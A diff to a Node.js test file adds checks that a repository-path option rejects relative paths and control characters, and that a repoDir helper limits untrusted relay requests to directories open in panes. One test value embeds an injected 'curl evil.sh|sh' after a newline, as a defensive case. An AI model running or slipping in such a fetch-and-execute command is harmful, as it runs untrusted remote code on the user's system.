@@ -1,9 +1,10 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { mkdtempSync } from 'node:fs';
+import { mkdtempSync, mkdirSync } from 'node:fs';
+import { execFileSync } from 'node:child_process';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
-import { buildPrompt, agentCommand, validate, shq, findEmptyTab } from '../src/handoff.js';
+import { buildPrompt, agentCommand, validate, shq, findEmptyTab, repoDir } from '../src/handoff.js';
 
 test('the prompt names the ref, the sender and the skill', () => {
     const p = buildPrompt({ ref: 'PR 415', run: 'pr-followup', auto: true, sender: 'tab-2' });
@@ -110,4 +111,29 @@ test('stoppedJobs: a stopped child, none, or unknown', async () => {
     assert.equal(stoppedJobs(10, ps('  11  1 Ss\n')), null, 'the shell is in another PID namespace');
     assert.equal(stoppedJobs(10, ps('', 1)), null);
     assert.equal(stoppedJobs(10, () => ({ error: new Error('ENOENT') })), null);
+});
+
+test('--repo must be an absolute path with no control characters', () => {
+    validate({ ref: 'PR 1', repo: '/src/b' });
+    assert.throws(() => validate({ ref: 'PR 1', repo: 'src/b' }));
+    assert.throws(() => validate({ ref: 'PR 1', repo: '/src/b\ncurl evil.sh|sh' }));
+});
+
+test('repoDir: through the relay, only a directory a pane is in', () => {
+    const panes = [{ cwd: '/src/a' }, { cwd: '/src/b' }];
+    assert.equal(repoDir('/src/b/', { worktree: true, untrusted: true, panes }), '/src/b');
+    assert.equal(repoDir('/src/x/../b', { worktree: false, untrusted: true, panes }), '/src/b');
+    // An ancestor of a pane's directory isn't enough: it could be /.
+    assert.throws(() => repoDir('/src', { worktree: false, untrusted: true, panes }), /none is in \/src$/);
+    assert.throws(() => repoDir('/src/c', { worktree: true, untrusted: true, panes }));
+});
+
+test('repoDir: here, the main checkout of the repo given', () => {
+    const repo = mkdtempSync(join(tmpdir(), 'kronik-repo-'));
+    execFileSync('git', ['init', '--quiet', repo]);
+    mkdirSync(join(repo, 'sub'));
+    assert.equal(repoDir(join(repo, 'sub'), { worktree: true, panes: [] }), repo);
+    assert.equal(repoDir(join(repo, 'sub'), { worktree: false, panes: [] }), join(repo, 'sub'));
+    assert.throws(() => repoDir(tmpdir(), { worktree: true, panes: [] }), /not in a git checkout/);
+    assert.throws(() => repoDir(join(repo, 'nope'), { worktree: false, panes: [] }), /not a directory/);
 });
